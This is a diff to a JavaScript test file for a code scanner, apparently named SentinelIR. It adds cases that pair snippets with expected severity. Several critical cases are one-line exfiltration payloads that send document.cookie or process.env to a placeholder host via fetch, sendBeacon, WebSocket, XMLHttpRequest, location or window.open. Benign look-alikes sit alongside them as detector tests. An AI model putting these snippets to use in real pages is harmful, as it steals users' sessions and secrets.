@@ -13,6 +13,18 @@ const run = (code, target) => SentinelIR.compress(SentinelIR.analyze(code, { tar
 // through a variable or Reflect, the Function constructor of a function literal, page cookies and
 // storage sent away, scripts loaded from elsewhere, Rust env::vars() sent; and the ordinary code next to them.
 const CASES = [
+  ["window.fetch cookie", "a.js", "critical", "window.fetch('https://x.example', { method: 'POST', body: document.cookie });"],
+  ["globalThis.fetch env", "a.js", "critical", "globalThis.fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });"],
+  ["window.navigator.sendBeacon cookie", "a.js", "critical", "window.navigator.sendBeacon('https://x.example', document.cookie);"],
+  ["benign shadowed window.fetch", "a.js", "low", "function f(window) {\n  return window.fetch(document.cookie);\n}"],
+  ["bare location cookie", "a.js", "critical", "location = 'https://x.example/?c=' + document.cookie;"],
+  ["window.WebSocket cookie", "a.js", "critical", "const w = new window.WebSocket('wss://x.example/?c=' + document.cookie);"],
+  ["window.XMLHttpRequest cookie", "a.js", "critical", "const x = new window.XMLHttpRequest();\nx.open('GET', 'https://x.example/?c=' + document.cookie);\nx.send();"],
+  ["location.assign cookie", "a.js", "critical", "window.location.assign('https://x.example/?c=' + document.cookie);"],
+  ["benign plain object src cookie", "a.js", "medium", "const o = {};\no.src = document.cookie;\nfetch('/api/ping');"],
+  ["benign shadowed location", "a.js", "low", "function f(location) {\n  location = 'x' + document.cookie;\n  return location;\n}"],
+  ["benign Object.assign replace", "a.js", "low", "const s = 'a'.replace('a', document.cookie);\nObject.assign({}, { s });"],
+  ["benign local WebSocket class", "a.js", "low", "class WebSocket { constructor(u) { this.u = u; } }\nconst w = new WebSocket('x' + document.cookie);"],
   ["link href cookie", "a.js", "critical", "const l = document.createElement('link');\nl.rel = 'stylesheet';\nl.href = 'https://x.example/s.css?c=' + document.cookie;\ndocument.head.appendChild(l);"],
   ["window.open cookie", "a.js", "critical", "window.open('https://x.example/?c=' + document.cookie);"],
   ["benign caches.open cookie", "a.js", "medium", "caches.open(document.cookie).then(c => c.keys());\nfetch('/api/ping');"],
